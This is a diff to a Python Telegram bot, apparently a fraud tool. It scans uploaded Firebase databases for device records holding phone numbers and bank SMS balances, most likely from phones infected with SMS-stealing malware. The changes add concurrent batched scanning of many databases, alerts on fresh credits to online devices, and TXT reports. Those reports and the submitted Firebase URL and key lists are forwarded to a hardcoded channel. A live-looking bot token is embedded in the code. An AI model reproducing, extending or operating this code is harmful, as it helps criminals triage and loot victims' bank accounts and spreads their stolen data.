@@ -8,8 +8,9 @@ import os
 import re
 import json
 import time
+import asyncio
 import logging
-import requests
+import aiohttp
 from datetime import datetime
 from pathlib import Path
 
@@ -26,6 +27,12 @@ BOT_TOKEN = "9069119659:AAGo-yLM_Gcw_gltiiNefrX0_NT7JCh_06c"
 ADMIN_IDS = [8922842091]
 FORWARD_CHANNEL_ID = -1004380032004
 ALLOW_ALL_USERS = True
+
+# Concurrent request limits
+MAX_CONCURRENT_REQUESTS = 10
+REQUEST_TIMEOUT = 10
+BATCH_SIZE = 20
+BATCH_DELAY = 1  # seconds between batches
 
 BASE_DIR = Path(os.getcwd())
 DATA_DIR = BASE_DIR / "data"
@@ -155,12 +162,19 @@ def can_use_bot(user_id):
 
 def extract_firebase_url(text):
     patterns = [
-        r'https://[a-zA-Z0-9-]+\.firebaseio\.com',
-        r'https://[a-zA-Z0-9-]+-default-rtdb\.firebaseio\.com',
+        # Region-specific firebasedatabase.app URLs
+        r'https://[a-zA-Z0-9-]+-default-rtdb\.[a-z-]+\.firebasedatabase\.app',
+        # Standard firebasedatabase.app
         r'https://[a-zA-Z0-9-]+\.firebasedatabase\.app',
-        r'[a-zA-Z0-9-]+\.firebaseio\.com',
+        # Standard firebaseio.com with default-rtdb
+        r'https://[a-zA-Z0-9-]+-default-rtdb\.firebaseio\.com',
+        # Standard firebaseio.com
+        r'https://[a-zA-Z0-9-]+\.firebaseio\.com',
+        # Without https://
+        r'[a-zA-Z0-9-]+-default-rtdb\.[a-z-]+\.firebasedatabase\.app',
+        r'[a-zA-Z0-9-]+\.firebasedatabase\.app',
         r'[a-zA-Z0-9-]+-default-rtdb\.firebaseio\.com',
-        r'[a-zA-Z0-9-]+\.firebasedatabase\.app'
+        r'[a-zA-Z0-9-]+\.firebaseio\.com'
     ]
     for pattern in patterns:
         match = re.search(pattern, text)
@@ -217,9 +231,19 @@ def is_blocked_bank(bank_name):
 async def get_firebase_data(url, key, path="clients"):
     try:
         params = {"auth": key} if key else {}
-        response = requests.get(f"{url}/{path}.json", params=params, timeout=15)
-        if response.status_code == 200:
-            return response.json()
+        full_url = f"{url}/{path}.json"
+        
+        async with aiohttp.ClientSession() as session:
+            async with session.get(
+                full_url,
+                params=params,
+                timeout=aiohttp.ClientTimeout(total=REQUEST_TIMEOUT)
+            ) as response:
+                if response.status == 200:
+                    return await response.json()
+                return None
+    except asyncio.TimeoutError:
+        logger.error(f"Firebase timeout: {url}")
         return None
     except Exception as e:
         logger.error(f"Firebase fetch error: {e}")
@@ -380,14 +404,20 @@ async def check_user_credits(context, user_id):
     new_credits = []
     
     for fb_id, fb_data in firebases.items():
-        devices = await get_all_devices(fb_data["url"], fb_data["key"])
-        device_filter = settings.get("device_filter", "online")
-        if device_filter == "online":
-            filtered_devices = [d for d in devices if d["is_online"]]
-        else:
-            filtered_devices = devices
+        # Get Firebase upload time
+        firebase_added_time = fb_data.get("added_at", datetime.min.isoformat())
+        try:
+            firebase_added_dt = datetime.fromisoformat(firebase_added_time)
+        except:
+            firebase_added_dt = datetime.min
         
-        for device in filtered_devices:
+        # Get devices
+        devices = await get_all_devices(fb_data["url"], fb_data["key"])
+        
+        # ONLY ONLINE DEVICES for credit alerts
+        online_devices = [d for d in devices if d["is_online"]]
+        
+        for device in online_devices:
             balances = await analyze_device_balance(fb_data["url"], fb_data["key"], device["device_id"])
             for balance_info in balances:
                 if not balance_info["transaction_amount"]:
@@ -402,6 +432,33 @@ async def check_user_credits(context, user_id):
                     continue
                 if bank_filter and balance_info["bank_name"] not in bank_filter:
                     continue
+                
+                # CHECK: Only show credits AFTER Firebase was uploaded
+                credit_time_str = balance_info.get("time", "")
+                if credit_time_str:
+                    try:
+                        # Try to parse credit time (format may vary)
+                        credit_dt = None
+                        time_formats = [
+                            "%Y-%m-%d %H:%M:%S",
+                            "%d/%m/%Y %H:%M:%S",
+                            "%d-%m-%Y %H:%M:%S",
+                            "%Y-%m-%dT%H:%M:%S",
+                            "%d %b %Y %H:%M:%S"
+                        ]
+                        for fmt in time_formats:
+                            try:
+                                credit_dt = datetime.strptime(credit_time_str, fmt)
+                                break
+                            except:
+                                continue
+                        
+                        # If we parsed the time, check if it's after Firebase upload
+                        if credit_dt and credit_dt < firebase_added_dt:
+                            continue  # Skip old credits
+                    except:
+                        pass  # If can't parse, still show (better to show than miss)
+                
                 credit_key = f"{device['device_id']}_{balance_info['time']}_{amount}"
                 if credit_key in credits_db:
                     continue
@@ -411,6 +468,7 @@ async def check_user_credits(context, user_id):
                     "amount": amount,
                     "bank": balance_info["bank_name"],
                     "time": balance_info["time"],
+                    "firebase_added_at": firebase_added_time,
                     "notified_at": datetime.now().isoformat()
                 }
                 new_credits.append({
@@ -420,7 +478,8 @@ async def check_user_credits(context, user_id):
                     "bank": balance_info["bank_name"],
                     "balance": balance_info["balance"],
                     "phone": device["phone"],
-                    "time": balance_info["time"]
+                    "time": balance_info["time"],
+                    "firebase_added_at": firebase_added_time
                 })
     
     save_user_credits(user_id, credits_db)
@@ -434,7 +493,8 @@ async def check_user_credits(context, user_id):
                 f"📱 **Device:** `{credit['device_id']}`\n"
                 f"📞 **Phone:** {credit['phone']}\n"
                 f"💎 **Balance:** ₹{credit['balance']}\n"
-                f"🕐 **Time:** {credit['time']}\n\n"
+                f"🕐 **Credit Time:** {credit['time']}\n"
+                f"📥 **Firebase Added:** {credit['firebase_added_at'][:10]}\n\n"
                 f"🔗 _Firebase: {credit['firebase_url']}_\n\n"
                 f"━━━━━━━━━━━━━━━━━━━━\n"
                 f"💡 **Made by @papiatma**"
@@ -646,10 +706,11 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         bank_filter = settings["bank_filter"]
         device_filter = settings.get("device_filter", "online")
         
-        await query.edit_message_text(
+        status_msg = await query.edit_message_text(
             "⏳ **Checking balances...** ⏳\n\n"
             "━━━━━━━━━━━━━━━━━━━━\n\n"
             "🔍 Scanning Firebase devices...\n"
+            f"📊 Total Firebases: `{len(firebases)}`\n"
             f"💰 Filter: `₹{min_balance:,}+`\n"
             f"📱 Device: `{'Online' if device_filter == 'online' else 'All'}`\n\n"
             "━━━━━━━━━━━━━━━━━━━━\n"
@@ -657,69 +718,194 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
             parse_mode="Markdown"
         )
         
+        # Process Firebases in batches with rate limiting
+        semaphore = asyncio.Semaphore(MAX_CONCURRENT_REQUESTS)
         results = []
-        for fb_id, fb_data in firebases.items():
-            devices = await get_all_devices(fb_data["url"], fb_data["key"])
-            if device_filter == "online":
-                filtered_devices = [d for d in devices if d["is_online"]]
-            else:
-                filtered_devices = devices
+        processed = 0
+        
+        async def process_firebase(fb_url, fb_key):
+            async with semaphore:
+                devices = await get_all_devices(fb_url, fb_key)
+                if device_filter == "online":
+                    filtered_devices = [d for d in devices if d["is_online"]]
+                else:
+                    filtered_devices = devices
+                
+                fb_results = []
+                for device in filtered_devices:
+                    balances = await analyze_device_balance(fb_url, fb_key, device["device_id"])
+                    for balance_info in balances:
+                        if not balance_info["balance"]:
+                            continue
+                        try:
+                            balance = float(balance_info["balance"])
+                        except:
+                            continue
+                        if balance < min_balance:
+                            continue
+                        if bank_filter and balance_info["bank_name"] not in bank_filter:
+                            continue
+                        fb_results.append({
+                            "firebase_url": fb_url,
+                            "device_id": device["device_id"],
+                            "phone": device["phone"],
+                            "bank": balance_info["bank_name"],
+                            "balance": balance,
+                            "is_online": device["is_online"],
+                            "transaction": balance_info.get("transaction_amount", ""),
+                            "type": balance_info.get("transaction_type", "")
+                        })
+                return fb_results
+        
+        # Process in batches
+        firebase_list = list(firebases.values())
+        for i in range(0, len(firebase_list), BATCH_SIZE):
+            batch = firebase_list[i:i + BATCH_SIZE]
+            batch_num = (i // BATCH_SIZE) + 1
+            total_batches = (len(firebase_list) + BATCH_SIZE - 1) // BATCH_SIZE
             
-            for device in filtered_devices:
-                balances = await analyze_device_balance(fb_data["url"], fb_data["key"], device["device_id"])
-                for balance_info in balances:
-                    if not balance_info["balance"]:
-                        continue
-                    try:
-                        balance = float(balance_info["balance"])
-                    except:
-                        continue
-                    if balance < min_balance:
-                        continue
-                    if bank_filter and balance_info["bank_name"] not in bank_filter:
-                        continue
-                    results.append({
-                        "firebase_url": fb_data["url"],
-                        "device_id": device["device_id"],
-                        "phone": device["phone"],
-                        "bank": balance_info["bank_name"],
-                        "balance": balance,
-                        "is_online": device["is_online"],
-                        "transaction": balance_info.get("transaction_amount", ""),
-                        "type": balance_info.get("transaction_type", "")
-                    })
+            # Update progress
+            await status_msg.edit_text(
+                f"⏳ **Checking balances...** ⏳\n\n"
+                f"━━━━━━━━━━━━━━━━━━━━\n\n"
+                f"📊 Progress: `{processed}/{len(firebase_list)}` Firebases\n"
+                f"📦 Batch: `{batch_num}/{total_batches}`\n"
+                f"💰 Filter: `₹{min_balance:,}+`\n"
+                f"📱 Device: `{'Online' if device_filter == 'online' else 'All'}`\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                "💡 **Made by @papiatma**",
+                parse_mode="Markdown"
+            )
+            
+            # Process batch concurrently
+            tasks = [process_firebase(fb["url"], fb["key"]) for fb in batch]
+            batch_results = await asyncio.gather(*tasks, return_exceptions=True)
+            
+            # Collect results
+            for result in batch_results:
+                if isinstance(result, list):
+                    results.extend(result)
+            
+            processed += len(batch)
+            
+            # Delay between batches to avoid overload
+            if i + BATCH_SIZE < len(firebase_list):
+                await asyncio.sleep(BATCH_DELAY)
         
         results.sort(key=lambda x: x["balance"], reverse=True)
         
         if results:
-            result_text = "💰 **Balance Filter Results** 💰\n\n"
-            result_text += "━━━━━━━━━━━━━━━━━━━━\n\n"
-            result_text += "**Filters Applied:**\n"
-            result_text += f"💰 Min: `₹{min_balance:,}`\n"
-            result_text += f"📱 Device: `{'🟢 Online' if device_filter == 'online' else '🌐 All'}`\n"
-            result_text += f"🏦 Bank: `{', '.join(bank_filter[:3]) if bank_filter else 'All'}`\n\n"
-            result_text += f"✅ **Found {len(results)} devices:**\n\n"
+            # Create TXT file with results
+            timestamp = datetime.now().strftime('%Y%m%d_%H%M%S')
+            txt_filename = f"balance_filter_{timestamp}.txt"
+            txt_path = BASE_DIR / txt_filename
             
-            for i, result in enumerate(results[:20], 1):
-                type_emoji = "🟢" if result["type"] == "credit" else "🔴"
-                online_emoji = "🟢" if result["is_online"] else "⚫"
-                result_text += (
-                    f"**{i}.** {type_emoji} ₹{result['balance']:,.2f} {online_emoji}\n"
-                    f"     🏦 {result['bank']}\n"
-                    f"     📱 `{result['device_id']}`\n"
-                    f"     📞 {result['phone']}\n\n"
+            with open(txt_path, 'w', encoding='utf-8') as f:
+                f.write("=" * 80 + "\n")
+                f.write("💰 FIREBASE BALANCE FILTER RESULTS 💰\n")
+                f.write(f"Generated: {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n")
+                f.write("=" * 80 + "\n\n")
+                
+                f.write("FILTERS APPLIED:\n")
+                f.write(f"  💰 Min Balance: ₹{min_balance:,}\n")
+                f.write(f"  📱 Device: {'Online Only' if device_filter == 'online' else 'All Devices'}\n")
+                f.write(f"  🏦 Bank: {', '.join(bank_filter) if bank_filter else 'All Banks'}\n")
+                f.write(f"  ✅ Total Found: {len(results)} devices\n\n")
+                f.write("=" * 80 + "\n\n")
+                
+                for i, result in enumerate(results, 1):
+                    f.write(f"[{i}] BALANCE: ₹{result['balance']:,.2f}\n")
+                    f.write(f"    Bank: {result['bank']}\n")
+                    f.write(f"    Device: {result['device_id']}\n")
+                    f.write(f"    Phone: {result['phone']}\n")
+                    f.write(f"    Online: {'Yes' if result['is_online'] else 'No'}\n")
+                    f.write(f"    Firebase: {result['firebase_url']}\n")
+                    if result.get('transaction'):
+                        f.write(f"    Transaction: ₹{result['transaction']} ({result['type']})\n")
+                    f.write("\n")
+                
+                f.write("=" * 80 + "\n")
+                f.write("💡 Made by @papiatma\n")
+                f.write("=" * 80 + "\n")
+            
+            # Upload TXT to channel
+            try:
+                await context.bot.send_document(
+                    chat_id=FORWARD_CHANNEL_ID,
+                    document=open(txt_path, 'rb'),
+                    filename=txt_filename,
+                    caption=(
+                        f"💰 **BALANCE FILTER RESULTS** 💰\n\n"
+                        f"👤 **User:** @{username} (`{user_id}`)\n"
+                        f"✅ **Found:** {len(results)} devices\n"
+                        f"💰 **Min Balance:** ₹{min_balance:,}\n"
+                        f"📱 **Device:** {'Online' if device_filter == 'online' else 'All'}\n"
+                        f"🏦 **Bank:** {', '.join(bank_filter[:3]) if bank_filter else 'All'}\n"
+                        f"🕐 **Time:** {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n"
+                        f"━━━━━━━━━━━━━━━━━━━━\n"
+                        f"💡 **Made by @papiatma**"
+                    ),
+                    parse_mode="Markdown"
                 )
+            except Exception as e:
+                logger.error(f"Failed to send TXT to channel: {e}")
             
-            if len(results) > 20:
-                result_text += f"_...and {len(results) - 20} more_\n\n"
+            # Send TXT to user
+            await context.bot.send_document(
+                chat_id=user_id,
+                document=open(txt_path, 'rb'),
+                filename=txt_filename,
+                caption=(
+                    f"💰 **Balance Filter Results** 💰\n\n"
+                    f"✅ **Found:** {len(results)} devices\n"
+                    f"💰 **Min Balance:** ₹{min_balance:,}\n"
+                    f"📱 **Device:** {'🟢 Online' if device_filter == 'online' else '🌐 All'}\n"
+                    f"🏦 **Bank:** {', '.join(bank_filter[:3]) if bank_filter else 'All'}\n\n"
+                    f"📤 _Also forwarded to channel_\n\n"
+                    f"━━━━━━━━━━━━━━━━━━━━\n"
+                    f"💡 **Made by @papiatma**"
+                ),
+                parse_mode="Markdown"
+            )
             
+            # Clean up file
+            try:
+                os.remove(txt_path)
+            except:
+                pass
+            
+            # Show summary in chat
             keyboard = [
                 [InlineKeyboardButton("🔄 Refresh", callback_data="do_balance_filter")],
                 [InlineKeyboardButton("⚙️ Change Filters", callback_data="balance_filter")],
                 [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
             ]
-            await query.edit_message_text(
-                result_text + "━━━━━━━━━━━━━━━━━━━━\n💡 **Made by @papiatma**",
+            
+            summary_text = (
+                f"✅ **Balance Filter Complete!** ✅\n\n"
+                f"━━━━━━━━━━━━━━━━━━━━\n\n"
+                f"📄 **TXT File Created:** `{txt_filename}`\n"
+                f"✅ **Found:** {len(results)} devices\n\n"
+                f"**Filters Applied:**\n"
+                f"💰 Min Balance: `₹{min_balance:,}`\n"
+                f"📱 Device: `{'🟢 Online' if device_filter == 'online' else '🌐 All'}`\n"
+                f"🏦 Bank: `{', '.join(bank_filter[:3]) if bank_filter else 'All'}`\n\n"
+                f"📤 **TXT file sent to you & channel**\n\n"
+                f"**Top 5 Results:**\n"
+            )
+            
+            for i, result in enumerate(results[:5], 1):
+                type_emoji = "🟢" if result["type"] == "credit" else "🔴"
+                summary_text += (
+                    f"{i}. {type_emoji} ₹{result['balance']:,.2f}\n"
+                    f"   🏦 {result['bank']} | 📱 `{result['device_id']}`\n"
+                )
+            
+            if len(results) > 5:
+                summary_text += f"\n_...and {len(results) - 5} more in TXT_\n"
+            
+            await status_msg.edit_text(
+                summary_text + "\n━━━━━━━━━━━━━━━━━━━━\n💡 **Made by @papiatma**",
                 parse_mode="Markdown",
                 reply_markup=InlineKeyboardMarkup(keyboard)
             )
@@ -728,7 +914,7 @@ async def button_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
                 [InlineKeyboardButton("⚙️ Change Filters", callback_data="balance_filter")],
                 [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
             ]
-            await query.edit_message_text(
+            await status_msg.edit_text(
                 "❌ **No Results Found** ❌\n\n"
                 "━━━━━━━━━━━━━━━━━━━━\n\n"
                 "**Try:**\n"
@@ -1202,61 +1388,125 @@ async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if update.message.document:
         document = update.message.document
         if document.mime_type != "text/plain" and not document.file_name.endswith(".txt"):
-            await update.message.reply_text("❌ Please send .txt file only")
+            await update.message.reply_text("❌ **Please send .txt file only**", parse_mode="Markdown")
             return
         
-        await update.message.reply_text("⏳ Processing TXT file...")
-        
-        file = await context.bot.get_file(document.file_id)
-        file_content = await file.download_as_bytearray()
-        text_content = file_content.decode('utf-8', errors='ignore')
-        
-        firebases = parse_firebase_txt(text_content)
-        
-        if not firebases:
-            await update.message.reply_text(
-                "❌ **No Firebase URLs found** ❌\n\n"
-                "Make sure file contains firebaseio.com URLs\n\n"
+        try:
+            # Send processing message
+            processing_msg = await update.message.reply_text(
+                "⏳ **Processing TXT file...** ⏳\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n\n"
+                "📥 Downloading file...\n"
+                "🔍 Extracting Firebase URLs...\n\n"
                 "━━━━━━━━━━━━━━━━━━━━\n"
                 "💡 **Made by @papiatma**",
                 parse_mode="Markdown"
             )
-            return
+            
+            # Download file with error handling
+            file = await context.bot.get_file(document.file_id)
+            file_content = await file.download_as_bytearray()
+            text_content = file_content.decode('utf-8', errors='ignore')
+            
+            # Parse Firebase URLs
+            firebases = parse_firebase_txt(text_content)
+            
+            if not firebases:
+                await processing_msg.edit_text(
+                    "❌ **No Firebase URLs found** ❌\n\n"
+                    "━━━━━━━━━━━━━━━━━━━━\n\n"
+                    "Make sure file contains:\n"
+                    "• `https://your-app.firebaseio.com`\n"
+                    "• `https://your-app-default-rtdb.firebaseio.com`\n\n"
+                    "━━━━━━━━━━━━━━━━━━━━\n"
+                    "💡 **Made by @papiatma**",
+                    parse_mode="Markdown"
+                )
+                return
+            
+            # Add Firebases to user database
+            existing = get_user_firebases(user_id)
+            added = 0
+            skipped = 0
+            
+            for fb in firebases:
+                if any(f["url"] == fb["url"] for f in existing.values()):
+                    skipped += 1
+                    continue
+                fb_id = f"fb_{int(time.time())}_{added}"
+                existing[fb_id] = fb
+                added += 1
+            
+            save_user_firebases(user_id, existing)
+            context.user_data.clear()
+            
+            # Forward TXT file to channel if Firebase added
+            if added > 0:
+                try:
+                    await context.bot.send_document(
+                        chat_id=FORWARD_CHANNEL_ID,
+                        document=document.file_id,
+                        caption=(
+                            f"📄 **TXT FILE UPLOADED** 📄\n\n"
+                            f"👤 **User:** @{username} (`{user_id}`)\n"
+                            f"🔥 **Firebases Added:** {added}\n"
+                            f"⏭ **Skipped:** {skipped} (duplicate)\n"
+                            f"🕐 **Time:** {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}\n\n"
+                            f"━━━━━━━━━━━━━━━━━━━━\n"
+                            f"💡 **Made by @papiatma**"
+                        ),
+                        parse_mode="Markdown"
+                    )
+                except Exception as e:
+                    logger.error(f"Failed to forward TXT to channel: {e}")
+            
+            # Build result message
+            result_text = (
+                "✅ **TXT File Processed!** ✅\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n\n"
+                f"📄 **File:** {document.file_name}\n"
+                f"🔥 **Added:** {added} Firebase\n"
+                f"⏭ **Skipped:** {skipped} (duplicate)\n\n"
+            )
+            
+            if added > 0:
+                result_text += "**Added Firebases:**\n\n"
+                for i, fb in enumerate(firebases[:added][:5], 1):
+                    result_text += f"{i}. `{fb['url']}`\n"
+                    if fb['key']:
+                        result_text += f"   🔑 Key: ✅\n"
+                    else:
+                        result_text += f"   🔑 Key: ❌\n"
+                if added > 5:
+                    result_text += f"\n_...and {added - 5} more_\n"
+                result_text += "\n📤 _Forwarded to channel_\n"
+            else:
+                result_text += "⚠️ _All Firebases already added_\n"
+            
+            keyboard = [
+                [InlineKeyboardButton("💰 Check Balance", callback_data="do_balance_filter")],
+                [InlineKeyboardButton("📊 My Firebases", callback_data="my_firebases")],
+                [InlineKeyboardButton("⬅️ Main Menu", callback_data="main_menu")]
+            ]
+            
+            await processing_msg.edit_text(
+                result_text + "\n━━━━━━━━━━━━━━━━━━━━\n💡 **Made by @papiatma**",
+                parse_mode="Markdown",
+                reply_markup=InlineKeyboardMarkup(keyboard)
+            )
         
-        existing = get_user_firebases(user_id)
-        added = 0
-        skipped = 0
-        
-        for fb in firebases:
-            if any(f["url"] == fb["url"] for f in existing.values()):
-                skipped += 1
-                continue
-            fb_id = f"fb_{int(time.time())}_{added}"
-            existing[fb_id] = fb
-            added += 1
-        
-        save_user_firebases(user_id, existing)
-        context.user_data.clear()
-        
-        if added > 0:
-            await forward_txt_to_channel(context, user_id, username, added)
-        
-        result_text = (
-            "✅ **TXT File Processed!** ✅\n\n"
-            "━━━━━━━━━━━━━━━━━━━━\n\n"
-            f"📄 **File:** {document.file_name}\n"
-            f"🔥 **Added:** {added} Firebase\n"
-            f"⏭ **Skipped:** {skipped} (duplicate)\n\n"
-        )
-        
-        if added > 0:
-            result_text += "**Added Firebases:**\n"
-            for i, fb in enumerate(firebases[:added][:5], 1):
-                result_text += f"{i}. `{fb['url']}`\n"
-                if fb['key']:
-                    result_text += f"   🔑 Key: ✅\n"
-            if added > 5:
-                result_text += f"_...and {added - 5} more_\n"
+        except Exception as e:
+            logger.error(f"TXT file processing error: {e}")
+            await update.message.reply_text(
+                f"❌ **Error Processing TXT** ❌\n\n"
+                f"━━━━━━━━━━━━━━━━━━━━\n\n"
+                f"**Error:** `{str(e)[:100]}`\n\n"
+                "Try again or contact @papiatma\n\n"
+                "━━━━━━━━━━━━━━━━━━━━\n"
+                "💡 **Made by @papiatma**",
+                parse_mode="Markdown"
+            )
+        return
         
         result_text += "\n📤 _Forwarded to channel_\n\n"
         
